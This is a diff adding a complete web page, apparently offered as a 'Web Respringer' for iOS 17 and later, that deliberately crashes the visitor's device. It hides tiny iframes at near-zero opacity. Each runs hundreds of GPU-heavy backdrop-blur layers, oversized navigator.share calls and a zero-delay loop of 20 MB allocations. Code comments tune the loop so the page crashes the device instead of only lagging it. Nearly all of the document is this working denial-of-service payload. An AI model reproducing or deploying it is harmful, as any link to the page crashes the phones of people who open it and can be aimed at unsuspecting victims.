@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<meta property="og:title" content="Web Respringer">
+<meta property="og:description" content="Respring on the Web!">
+<title>Respring</title>
+<style>
+  html, body {
+    margin: 0; height: 100%;
+    background: #000; color: #fff;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+    overflow: hidden;
+  }
+  #loader {
+    position: fixed; inset: 0; z-index: 2;
+    display: flex; flex-direction: column;
+    justify-content: center; align-items: center;
+    text-align: center; padding: 24px;
+    text-shadow: 0 0 10px #000;
+  }
+  #loader a { color: #1ad2dc; }
+  .small { font-size: 12px; opacity: .65; }
+  #pool {
+    position: fixed; top: 0; left: 0;
+    width: 1px; height: 1px;
+    overflow: hidden;
+    opacity: 0.05;
+    pointer-events: none;
+    z-index: 1;
+  }
+  #pool iframe {
+    width: 1px; height: 1px;
+    border: none;
+    display: block;
+  }
+</style>
+</head>
+<body>
+
+<div id="loader">
+  <div>Respringing…</div>
+  <div class="small" style="margin-top:16px">
+    Didn't work? Check if your iOS is supported, and DM me on Discord.
+  </div>
+  <div class="small" style="margin-top:8px">
+    Supported iOS versions: iOS 17.0+ (latest included)
+  </div>
+  <div class="small" style="margin-top:16px">
+    © 2026 <span class="me">neonmodder123</span> ·
+    Licensed under <a href="https://opensource.org/license/mit/" target="_blank" rel="noopener">MIT</a>.<br>
+    Modifying without credit is a violation of the license.
+  </div>
+</div>
+
+<div id="pool"></div>
+
+<script>
+(function () {
+  "use strict";
+
+  // ---- tuning ----
+  var POOL            = 6;    // how many churn contexts open concurrently
+  var ALLOC_MB        = 20;   // size of each throw-fast allocation
+  var ALLOCS_PER_TICK = 4;    // allocations per setInterval tick
+  var STAGGER_MS      = 10;   // gap between opening each context
+
+  // ---- reload-loop guard ----
+  var KEY = "webrespring:ts";
+  try {
+    var t = Number(localStorage.getItem(KEY) || 0);
+    if (t && (Date.now() - t) < 5000) return;
+    localStorage.setItem(KEY, String(Date.now()));
+  } catch (e) {}
+
+  var pool = document.getElementById("pool");
+
+  // The working mechanism, unchanged in spirit:
+  // getRandomValues() throws on >65536 bytes BEFORE touching the buffer,
+  // so every tick is a pure alloc/free churn (mmap/munmap). Do NOT chunk
+  // it and do NOT touch the pages — that turns the crash into mere lag.
+  var inner = `
+<html><body style="margin:0;overflow:hidden">
+<script>
+const container = document.createElement('div');
+container.style.cssText = 'perspective:1px; perspective-origin:9999999% 9999999%;';
+document.body.appendChild(container);
+for (let i = 0; i < 500; i++) {
+  let d = document.createElement('div');
+  d.style.cssText = 'position:absolute;width:100vw;height:100vh;backdrop-filter:blur(100px);-webkit-backdrop-filter:blur(100px);transform:translate3d(100000px,100000px,' + i + 'px) rotateY(90deg);opacity:.99;';
+  container.appendChild(d);
+}
+setInterval(() => {
+  try { navigator.share({ title: 'R', text: 'R'.repeat(100000) }); } catch (e) {}
+  for (let k = 0; k < ${ALLOCS_PER_TICK}; k++) {
+    let x = new Uint8Array(1024 * 1024 * ${ALLOC_MB});
+    try { crypto.getRandomValues(x); } catch (e) {}
+  }
+}, 0);
+<\/script></body></html>
+`;
+
+  function spawn(isMain) {
+    var f = document.createElement("iframe");
+    f.setAttribute("sandbox", "allow-forms allow-modals allow-scripts allow-same-origin");
+    if (isMain) f.id = "respring-iframe";
+    f.srcdoc = inner;
+    pool.appendChild(f);
+  }
+
+  // Primary context goes first, then the rest open rapid-fire behind it.
+  spawn(true);
+  for (var i = 1; i < POOL; i++) {
+    (function (idx) {
+      setTimeout(function () { spawn(false); }, idx * STAGGER_MS);
+    })(i);
+  }
+})();
+</script>
+</body>
+</html>
